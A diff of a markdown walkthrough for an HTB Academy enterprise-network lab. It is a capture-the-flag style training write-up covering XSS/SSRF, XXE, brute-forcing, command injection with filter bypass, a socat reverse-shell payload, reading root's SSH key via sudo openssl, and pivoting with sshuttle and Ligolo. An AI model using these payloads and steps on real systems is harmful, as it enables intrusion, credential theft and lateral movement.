-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p029_03.jpg)
-*_Figure 29.3 — Lab execution and output verification (Page 29)_*
+*Figure 29.3 — Lab execution and output verification (Page 29)*
 
 
-It takes a word value as well. Now lets test it further with html injection, lets
+It takes a word value as well. Now let's test it further with html injection, let's
 enter the mark-up
 <h1>test</h1>
 
 
 It works, now it is displayed as title.
 
-Lets try to perform SSRF – Server Side Request Forgery attack, based on this
+Let's try to perform SSRF – Server Side Request Forgery attack, based on this
 guide – we will get the flag by entering this script:
 ```html
 <script>
@@ -751,13 +766,13 @@ x.send();
 ```
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p030_03.jpg)
-*_Figure 30.3 — Lab execution and output verification (Page 30)_*
+*Figure 30.3 — Lab execution and output verification (Page 30)*
 
 
 > **Lab Question (Page 31)**: Register an account and log in to the Gitlab instance. Submit the flag value (flag format : HTB{}).
@@ -770,7 +785,7 @@ x.send();
 First, we will need do initial configuration on vhost
 'gitlab.inlanefreight.local' and the target IP .
 
-Lets to to the website, and enter 'register now':
+Let's to to the website, and enter 'register now':
 
 And create a user.
 When created, we will be in the user's dashboard, we go to 'Explore public
@@ -779,13 +794,13 @@ projects:
 Then we go to 'All' and immediately spot the flag:
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p031_01.png)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.3 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p031_03.jpg)
-*_Figure 31.3 — Lab execution and output verification (Page 31)_*
+*Figure 31.3 — Lab execution and output verification (Page 31)*
 
 
 > **Lab Question (Page 32)**: Use the XXE vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
@@ -797,12 +812,12 @@ Then we go to 'All' and immediately spot the flag:
 
 First, we will need do initial configuration on vhost
 'shopdev2.inlanefreight.local' and the target IP .
-Lets start burpsuite, and open its specialized browser.
+Let's start burpsuite, and open its specialized browser.
 burpsuite
 ```bash
 set the interceptor off.
 ```
-Then lets enter in the browser to
+Then let's enter in the browser to
 `http://shopdev2.inlanefreight.local`
 
 
@@ -810,45 +825,43 @@ And we are at the login page. Trying the default credentials 'admin:admin'
 works.
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p032_01.png)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 
-And we are in. lets add some item and go to My Cart:
+And we are in. let's add some item and go to My Cart:
 
 
-```bash
 Set the interceptor on, and select 'I AGREE' →  'COMPLETE PURCHASE':
-```
 
 →
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p033_02.jpg)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p033_03.png)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.4 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p033_04.jpg)
-*_Figure 33.4 — Lab execution and output verification (Page 33)_*
+*Figure 33.4 — Lab execution and output verification (Page 33)*
 
 
 And here is the intercepted burpsuite request:
 
-Lets send it to a repeater (right click on the request  →  Send to Repeater):
+Let's send it to a repeater (right click on the request  →  Send to Repeater):
 
 And open the request on the repeater:
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p034_01.jpg)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p034_02.jpg)
-*_Figure 34.2 — Lab execution and output verification (Page 34)_*
+*Figure 34.2 — Lab execution and output verification (Page 34)*
 
 
 We will replace the existing xml in the request with this xml script:
@@ -869,10 +882,10 @@ undefined
 ```
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p035_02.jpg)
-*_Figure 35.2 — Lab execution and output verification (Page 35)_*
+*Figure 35.2 — Lab execution and output verification (Page 35)*
 
 
 > **Lab Question (Page 36)**: Use the command injection vulnerability to find a flag in the web root. Submit the flag value as your answer (flag format: HTB{}).
@@ -897,21 +910,21 @@ monitoring.inlanefreight.local http-post-form
 Credentials!"
 to bruteforce the admin user:
 
-The credentials are 'admin:12qwaszx', lets open the website in burpsuite
-browser (interceptor off), and lets login!
+The credentials are 'admin:12qwaszx', let's open the website in burpsuite
+browser (interceptor off), and let's login!
 
 We got to some terminal page.
 Entering:
 help
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p036_01.jpg)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p036_03.png)
-*_Figure 36.3 — Lab execution and output verification (Page 36)_*
+*Figure 36.3 — Lab execution and output verification (Page 36)*
 
 
 Gives us the commands we can use, and confirms that terminal holds a
@@ -919,38 +932,38 @@ restricted shell.
 The connection_test looks interesting, for example if we try 'connection_test
 127.0.0.1':
 
-There is a connection. Lets try it again, but this time with burpsuite interceptor
+There is a connection. Let's try it again, but this time with burpsuite interceptor
 on:
 
 The intercepted request indicates a request is being sent to 'ping.php' page
-Now, when attempting to enter a different IP , lets say '8.8.8.8':
+Now, when attempting to enter a different IP , let's say '8.8.8.8':
 
 Will also reveal:
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p037_01.png)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p037_02.png)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.3 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p037_03.jpg)
-*_Figure 37.3 — Lab execution and output verification (Page 37)_*
+*Figure 37.3 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.4 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p037_04.png)
-*_Figure 37.4 — Lab execution and output verification (Page 37)_*
+*Figure 37.4 — Lab execution and output verification (Page 37)*
 
 
 The the parameter IP in the request is '127.0.0.1' .
 It means that no matter what input we put in the terminal – the IP '127.0.0.1'
 (localhost) will be tested, therefore we always get 'Sucsess'(which the printing
 of which can be client side response and even comes from the server as it
-appears even when the interceptor is on). Anyway lets get the request to a
+appears even when the interceptor is on). Anyway let's get the request to a
 repeater for some trial and error:
 
 For example when I changed in the request itself (and not the terminal) the IP
 to '8.8.8.8' – we got the actual response – no connection.
 We also got the genuine command response.
-From here to command injection the path is short: lets try enter the next
+From here to command injection the path is short: let's try enter the next
 parameter: '127.0.0.1%0als'
 Where '%0a' is the ascii for new space – a method to bypass restrictions put in
 place:
@@ -960,13 +973,13 @@ Here is the flag, the obvious thing to try is to obtain it with
 against ' ' (space), or even the URL encoded version of it '%20' .
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p038_01.png)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p038_02.jpg)
-*_Figure 38.2 — Lab execution and output verification (Page 38)_*
+*Figure 38.2 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.3 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p038_03.jpg)
-*_Figure 38.3 — Lab execution and output verification (Page 38)_*
+*Figure 38.3 — Lab execution and output verification (Page 38)*
 
 
 We will instead use the '$IFS' or 'Internal Field Separator' – environment
@@ -975,7 +988,7 @@ into words. By default, $IFS contains a space, a tab, and a newline character .
 So we will attempt the parameter: '127.0.0.1%0acat${IFS}00112233_flag.txt'
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p039_01.jpg)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 
 ### Initial Access
@@ -989,12 +1002,12 @@ So we will attempt the parameter: '127.0.0.1%0acat${IFS}00112233_flag.txt'
 
 we continue from where we left of in the last question (the command
 injection establishement in 'monitoring.inlanefreight.local') – we will use
-'socat' to establish reverse shell to the pwnbox. First lets confirm 'socat' indeed
+'socat' to establish reverse shell to the pwnbox. First let's confirm 'socat' indeed
 exists in the target machine, we will use the payload:
 '127.0.0.1%0awhich${IFS}socat':
 
 Here it is.
-Now, lets initiate netcat listener in the pwnbox:
+Now, let's initiate netcat listener in the pwnbox:
 ```bash
 nc -lnvp 4444
 ```
@@ -1004,13 +1017,13 @@ And on the repeater, we enter the payload:
 '127.0.0.1%0asocat${IFS}TCP4:10.10.14.135:4444${IFS}EXEC:bash'
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p040_01.jpg)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p040_02.jpg)
-*_Figure 40.2 — Lab execution and output verification (Page 40)_*
+*Figure 40.2 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.3 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p040_03.png)
-*_Figure 40.3 — Lab execution and output verification (Page 40)_*
+*Figure 40.3 — Lab execution and output verification (Page 40)*
 
 
 The Response box is empty.. but checking the listener:
@@ -1020,10 +1033,10 @@ We got shell! Now without the restrictions interferrences:
 We can obtain the flag at once.
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p041_01.jpg)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p041_02.jpg)
-*_Figure 41.2 — Lab execution and output verification (Page 41)_*
+*Figure 41.2 — Lab execution and output verification (Page 41)*
 
 
 ### Post-Exploitation Persistence
@@ -1036,15 +1049,15 @@ We can obtain the flag at once.
 #### Technical Methodology & Exploit Execution:
 
 continuing from where we left off in the previous question (obtaining
-reverses shell to 'monitoring.inlanefreight.local') – first lets try to improve our
+reverses shell to 'monitoring.inlanefreight.local') – first let's try to improve our
 terminal, using socat.
-First lets initiate socat listener on out attacker machine:
+First let's initiate socat listener on out attacker machine:
 ```bash
 socat file:`tty`,raw,echo=0 tcp-listen:4445
 ```
 
 
-Now on the shell we obtained, lets run the command:
+Now on the shell we obtained, let's run the command:
 ```bash
 socat exec:'bash -li',pty,stderr,setsid,sigint,sane
 ```
@@ -1059,13 +1072,13 @@ We have a second shell.
 The reason we did this is to obtain a much better, more comfortable terminal.
 
 ![Figure 42.1 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p042_01.jpg)
-*_Figure 42.1 — Lab execution and output verification (Page 42)_*
+*Figure 42.1 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.2 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p042_02.jpg)
-*_Figure 42.2 — Lab execution and output verification (Page 42)_*
+*Figure 42.2 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.3 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p042_03.jpg)
-*_Figure 42.3 — Lab execution and output verification (Page 42)_*
+*Figure 42.3 — Lab execution and output verification (Page 42)*
 
 
 *note – we can also use
@@ -1080,33 +1093,33 @@ From the section 'But we're going to try something a bit different using Socat. 
 for doing this is to get a proper terminal so we can run commands like su, sudo, ssh, use
 command completion, and open a text editor if needed.' . *
 Much better.
-Lets run
+Let's run
 id
 to see to what groups we belong:
 
 We belong to the group 'adm'.
 Looking to Linux Privilege Escalation writeup, section 'Privileged Groups' (page
 3) – adm group can access to /var/log.
-We will use the tool aureport (which shoule be pre installed in the target
+We will use the tool aureport (which should be pre installed in the target
 machine, we can always confirm with 'which aureport'). To work through the
 system logs and get us a summarized output of it:
 aureport --tty | less
 
 ![Figure 43.1 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p043_01.jpg)
-*_Figure 43.1 — Lab execution and output verification (Page 43)_*
+*Figure 43.1 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.2 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p043_02.jpg)
-*_Figure 43.2 — Lab execution and output verification (Page 43)_*
+*Figure 43.2 — Lab execution and output verification (Page 43)*
 
 
 We can observe in lines 3 and 4 there was a login with the credentials:
 'srvadm:ILFreightnixadm!'
-Ok lets exit from the 'less' mode with entering 'q' , and then we can su our way
+Ok let's exit from the 'less' mode with entering 'q' , and then we can su our way
 to 'sevadm':
 su srvadm
 and entering the password
 
-Lets get proper shell with 'bash':
+Let's get proper shell with 'bash':
 
 And check what sudo privileges we have with
 ```bash
@@ -1114,13 +1127,13 @@ sudo -l
 ```
 
 ![Figure 44.1 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p044_01.jpg)
-*_Figure 44.1 — Lab execution and output verification (Page 44)_*
+*Figure 44.1 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p044_02.jpg)
-*_Figure 44.2 — Lab execution and output verification (Page 44)_*
+*Figure 44.2 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.3 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p044_03.jpg)
-*_Figure 44.3 — Lab execution and output verification (Page 44)_*
+*Figure 44.3 — Lab execution and output verification (Page 44)*
 
 
 We can run /use/bin/openssl with root privileges.
@@ -1134,13 +1147,13 @@ sudo openssl enc -in "$LFILE"
 ```
 
 ![Figure 45.1 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p045_01.jpg)
-*_Figure 45.1 — Lab execution and output verification (Page 45)_*
+*Figure 45.1 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.2 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p045_02.png)
-*_Figure 45.2 — Lab execution and output verification (Page 45)_*
+*Figure 45.2 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.3 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p045_03.jpg)
-*_Figure 45.3 — Lab execution and output verification (Page 45)_*
+*Figure 45.3 — Lab execution and output verification (Page 45)*
 
 
 ### Internal Information Gathering
@@ -1154,7 +1167,7 @@ sudo openssl enc -in "$LFILE"
 
 continuing from where we left off in the previous question (obtaining
 /root/flag.txt from 'monitoring.inlanefreight.local' initial access) – we will need
-to investigate the root access further, lets use the same sudo method to read
+to investigate the root access further, let's use the same sudo method to read
 root's private ssh key: '/root/.ssh/id_rsa'
 LFILE='/root/.ssh/id_rsa'
 ```bash
@@ -1165,8 +1178,12 @@ And here is the beginning of the key:
 
 The whole key can be accessed here, for a direct access to root ssh, without
 redoing all of the prior steps, if needed.
-Lets put it in a file called 'id_rsa' in the attacking pwnbox, set the chmod to 600
+Let's put it in a file called 'id_rsa' in the attacking pwnbox, set the chmod to 600
+
+```bash
 touch id_rsa
+```
+
 ```bash
 echo '<private_key content>' > id_rsa
 chmod 600 id_rsa
@@ -1176,13 +1193,13 @@ chmod 600 id_rsa
 * *
 
 ![Figure 46.1 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p046_01.jpg)
-*_Figure 46.1 — Lab execution and output verification (Page 46)_*
+*Figure 46.1 — Lab execution and output verification (Page 46)*
 
 ![Figure 46.2 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p046_02.jpg)
-*_Figure 46.2 — Lab execution and output verification (Page 46)_*
+*Figure 46.2 — Lab execution and output verification (Page 46)*
 
 ![Figure 46.3 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p046_03.jpg)
-*_Figure 46.3 — Lab execution and output verification (Page 46)_*
+*Figure 46.3 — Lab execution and output verification (Page 46)*
 
 
 And then:
@@ -1196,12 +1213,12 @@ ssh -i ./id_rsa root@monitoring.inlanefreight.local
 
 We have a root shell!
 
-Now, lets run
+Now, let's run
 route -n
 to observe different networks the target machine is part of:
 
 The one relevant for us is the interface 'ens192' , with the network address of
-'172.16.0.0/16', lets examine that network and see what we can find.
+'172.16.0.0/16', let's examine that network and see what we can find.
 
 Now, the target machine lacks the tools that might be required for proper
 examination, so we will establish pivoting from the attacking pwnbox to the
@@ -1210,19 +1227,21 @@ shell) its called 'dmz01' – so we can directly communicate with any machine
 within the target network, from our pwnbox.
 
 ![Figure 47.1 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p047_01.jpg)
-*_Figure 47.1 — Lab execution and output verification (Page 47)_*
+*Figure 47.1 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.2 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p047_02.jpg)
-*_Figure 47.2 — Lab execution and output verification (Page 47)_*
+*Figure 47.2 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.3 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p047_03.jpg)
-*_Figure 47.3 — Lab execution and output verification (Page 47)_*
+*Figure 47.3 — Lab execution and output verification (Page 47)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-sshuttle -r root@monitoring.inlanefreight.local
-172.16.8.0/24 --ssh-cmd="ssh -i id_rsa"
+```bash
+sshuttle -r root@monitoring.inlanefreight.local 172.16.8.0/24 --ssh-cmd="ssh -i id_rsa"
+```
+
 *basically running the ssh with the sshuttle and gain the pivoting on the subnet
 '172.16.8.0/24 (a subnet of ens192 marked above).*:
 
@@ -1230,10 +1249,10 @@ Now – sshuttle forwards TCP connections only, it means pinging devices in the
 internal network WILL NOT WORK with sshuttle.
 
 ![Figure 48.1 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p048_01.jpg)
-*_Figure 48.1 — Lab execution and output verification (Page 48)_*
+*Figure 48.1 — Lab execution and output verification (Page 48)*
 
 
-We will get to the shuttle later on, first lets run a network scan – for that we
+We will get to the shuttle later on, first let's run a network scan – for that we
 will go back to the terminal with the established root ssh, and run the script:
 for i in $(seq 254); do ping 172.16.8.$i -c1 -W1 & done |
 ```bash
@@ -1245,7 +1264,10 @@ and sshuttle handles TCP traffic):
 
 
 Running
+
+```bash
 ifconfig ens192
+```
 
 
 Will tell us that the dmz01 IP on the internal network is '172.16.8.120' .
@@ -1256,21 +1278,21 @@ is no 'nano' text editor in 'dmz01' so we can either use 'vim' text editor, or
 bring it from the pwnbox, either way it should look like this:
 
 *** at real time during doing the module, I couldn't figure out how to use
-```bash
 nmap scan with shuttle, however revisiting the module months later – using
+```bash
 nmap scan with shuttle requires the use of the flags '-sT' and '-Pn'.
 ```
 We will now proceed with the second 2 – Ligolo, which will be used to get the
 solution. ***
 
 ![Figure 49.1 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p049_01.jpg)
-*_Figure 49.1 — Lab execution and output verification (Page 49)_*
+*Figure 49.1 — Lab execution and output verification (Page 49)*
 
 ![Figure 49.2 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p049_02.jpg)
-*_Figure 49.2 — Lab execution and output verification (Page 49)_*
+*Figure 49.2 — Lab execution and output verification (Page 49)*
 
 ![Figure 49.3 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p049_03.jpg)
-*_Figure 49.3 — Lab execution and output verification (Page 49)_*
+*Figure 49.3 — Lab execution and output verification (Page 49)*
 
 
 Method 2 – Ligolo:
@@ -1283,20 +1305,20 @@ Which by the time of this writing is NOT YET OPERATIONAL:
 Still a lot of bugs (which I've encountered myself).
 We will instead scroll download and use Ligolo-ng v0.6.2:
 
-An explaination on Ligolo can also be found in Active Directory Enumeration &
+An explanation on Ligolo can also be found in Active Directory Enumeration &
 Attacks writeup I made (pages 89-93), however in that writeup the ligolo was
 implemented on windows target machine, and not Linux target machine like in
 here – so the Ligolo setting will be covered here in full.
 ***
 
 ![Figure 50.1 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p050_01.png)
-*_Figure 50.1 — Lab execution and output verification (Page 50)_*
+*Figure 50.1 — Lab execution and output verification (Page 50)*
 
 ![Figure 50.2 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p050_02.png)
-*_Figure 50.2 — Lab execution and output verification (Page 50)_*
+*Figure 50.2 — Lab execution and output verification (Page 50)*
 
 ![Figure 50.3 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p050_03.png)
-*_Figure 50.3 — Lab execution and output verification (Page 50)_*
+*Figure 50.3 — Lab execution and output verification (Page 50)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1311,19 +1333,19 @@ pwnbox:
 
 dmz01:
 
-Lets extract it on the dmz01 using the command:
+Let's extract it on the dmz01 using the command:
 ```bash
 tar -xvf agent.gz
 ```
 
 ![Figure 51.1 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p051_01.png)
-*_Figure 51.1 — Lab execution and output verification (Page 51)_*
+*Figure 51.1 — Lab execution and output verification (Page 51)*
 
 ![Figure 51.2 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p051_02.jpg)
-*_Figure 51.2 — Lab execution and output verification (Page 51)_*
+*Figure 51.2 — Lab execution and output verification (Page 51)*
 
 ![Figure 51.3 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p051_03.png)
-*_Figure 51.3 — Lab execution and output verification (Page 51)_*
+*Figure 51.3 — Lab execution and output verification (Page 51)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1335,7 +1357,7 @@ chmod u+x agent
 
 Now the agent is ready to be executed, but we will not execute it yet.
 
-On the pwnbox, lets extract the proxy.gz in a similar manner:
+On the pwnbox, let's extract the proxy.gz in a similar manner:
 ```bash
 tar -xvf proxy.gz
 ```
@@ -1354,24 +1376,30 @@ sudo ip route add 172.16.8.0/24 dev ligolo
 *for more explanations about the commands: - go to this video. *
 
 ![Figure 52.1 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p052_01.jpg)
-*_Figure 52.1 — Lab execution and output verification (Page 52)_*
+*Figure 52.1 — Lab execution and output verification (Page 52)*
 
 ![Figure 52.2 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p052_02.png)
-*_Figure 52.2 — Lab execution and output verification (Page 52)_*
+*Figure 52.2 — Lab execution and output verification (Page 52)*
 
 ![Figure 52.3 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p052_03.png)
-*_Figure 52.3 — Lab execution and output verification (Page 52)_*
+*Figure 52.3 — Lab execution and output verification (Page 52)*
 
 ![Figure 52.4 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p052_04.jpg)
-*_Figure 52.4 — Lab execution and output verification (Page 52)_*
+*Figure 52.4 — Lab execution and output verification (Page 52)*
 
 
 Then, we run the proxy:
+
+```bash
 ./proxy -selfcert
+```
 
 
 Now we are ready to run the agent in dmz01:
-./agent -connect `<attacker-IP>`:11601 -ignore-cert
+
+```bash
+./agent -connect <attacker-IP>:11601 -ignore-cert
+```
 
 
 And on the proxy – we will get agent joined:
@@ -1383,13 +1411,13 @@ session
 start
 
 ![Figure 53.1 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p053_01.jpg)
-*_Figure 53.1 — Lab execution and output verification (Page 53)_*
+*Figure 53.1 — Lab execution and output verification (Page 53)*
 
 ![Figure 53.2 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p053_02.jpg)
-*_Figure 53.2 — Lab execution and output verification (Page 53)_*
+*Figure 53.2 — Lab execution and output verification (Page 53)*
 
 ![Figure 53.3 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p053_03.jpg)
-*_Figure 53.3 — Lab execution and output verification (Page 53)_*
+*Figure 53.3 — Lab execution and output verification (Page 53)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1397,13 +1425,13 @@ start
 fping -asgq 172.16.8.0/24 > alive_hosts.txt
 
 ![Figure 54.1 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p054_01.jpg)
-*_Figure 54.1 — Lab execution and output verification (Page 54)_*
+*Figure 54.1 — Lab execution and output verification (Page 54)*
 
 ![Figure 54.2 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p054_02.jpg)
-*_Figure 54.2 — Lab execution and output verification (Page 54)_*
+*Figure 54.2 — Lab execution and output verification (Page 54)*
 
 ![Figure 54.3 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p054_03.jpg)
-*_Figure 54.3 — Lab execution and output verification (Page 54)_*
+*Figure 54.3 — Lab execution and output verification (Page 54)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1413,13 +1441,13 @@ nmap --open -iL alive_hosts.txt -sV -sT p -1-10000
 ```
 
 ![Figure 55.1 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p055_01.jpg)
-*_Figure 55.1 — Lab execution and output verification (Page 55)_*
+*Figure 55.1 — Lab execution and output verification (Page 55)*
 
 ![Figure 55.2 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p055_02.jpg)
-*_Figure 55.2 — Lab execution and output verification (Page 55)_*
+*Figure 55.2 — Lab execution and output verification (Page 55)*
 
 ![Figure 55.3 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p055_03.jpg)
-*_Figure 55.3 — Lab execution and output verification (Page 55)_*
+*Figure 55.3 — Lab execution and output verification (Page 55)*
 
 
 172.16.8.3 is the Domain controller, it is running Active Directory related
@@ -1434,10 +1462,10 @@ For further details about the server, you can find it in the Footprinting module
 writeup I made, page 34.
 
